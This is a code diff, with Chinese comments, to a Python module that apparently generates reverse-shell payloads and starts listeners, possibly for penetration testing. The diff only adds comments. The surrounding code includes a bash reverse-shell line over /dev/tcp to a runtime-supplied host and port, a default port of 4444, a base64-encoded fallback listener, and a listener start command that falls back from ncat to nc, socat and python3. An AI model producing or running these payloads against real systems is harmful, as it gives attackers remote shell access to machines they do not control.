@@ -16,6 +16,7 @@ import urllib.parse
 LISTENER_DIR = "/data/listeners"
 DEFAULT_PORT = 4444
 
+# 无 ncat/nc/socat 时的兜底监听：接受连接并把对端数据写入日志（stdin 在后台为 /dev/null）。
 _LISTENER_PY = r'''
 import socket, sys, threading, datetime
 port = int(sys.argv[1])
@@ -44,6 +45,7 @@ while True:
 '''
 _LISTENER_PY_B64 = base64.b64encode(_LISTENER_PY.encode("utf-8")).decode("ascii")
 
+# 各语言反弹 shell（LHOST/LPORT 运行时填充）。
 def _payloads(lhost: str, lport: int) -> dict[str, str]:
     return {
         "bash": f"bash -i >& /dev/tcp/{lhost}/{lport} 0>&1",
@@ -137,6 +139,7 @@ def build_payload_text(lhost: str, lport: int, shell: str = "auto",
 
 
 def listener_start_cmd(port: int) -> str:
+    # 运行时按 ncat -> nc -> socat -> python3 兜底选择；pid/log 仍按端口落盘。
     return (
         f"mkdir -p {LISTENER_DIR} && "
         f"if [ -f {LISTENER_DIR}/{port}.pid ] && kill -0 \"$(cat {LISTENER_DIR}/{port}.pid)\" 2>/dev/null; then "
@@ -190,7 +193,7 @@ def parse_lhost(text: str) -> str:
         return ""
     ips: list[str] = []
     for line in str(text).splitlines():
-        if line.lstrip().startswith("$"):
+        if line.lstrip().startswith("$"):  # _exec_shell 会把命令本身回显在首行
             continue
         for ip in re.findall(r"(?<!\d)(?:\d{1,3}\.){3}\d{1,3}(?!\d)", line):
             parts = [int(x) for x in ip.split(".")]
